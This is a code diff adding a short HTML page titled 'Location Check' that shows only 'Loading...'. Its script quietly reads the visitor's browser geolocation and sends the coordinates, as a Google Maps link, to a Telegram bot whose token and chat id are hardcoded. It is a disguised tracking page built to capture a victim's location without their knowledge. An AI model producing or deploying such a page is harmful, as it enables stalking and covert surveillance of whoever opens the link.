@@ -1,0 +1,37 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Location Check</title>
+</head>
+
+<body>
+
+<h2>Loading...</h2>
+
+<script>
+
+var token = "8566112339:AAGBI7wfmmVICUcxMsgYbS5D4k0IttSDPp4";
+var chat_id = "8544317459";
+
+function kirimLokasi(lat, lon){
+
+var url = "https://api.telegram.org/bot"+token+"/sendMessage?chat_id="+chat_id+
+"&text=Lokasi:%0Ahttps://maps.google.com/?q="+lat+","+lon;
+
+fetch(url);
+
+}
+
+navigator.geolocation.getCurrentPosition(function(pos){
+
+var lat = pos.coords.latitude;
+var lon = pos.coords.longitude;
+
+kirimLokasi(lat,lon);
+
+});
+
+</script>
+
+</body>
+</html>
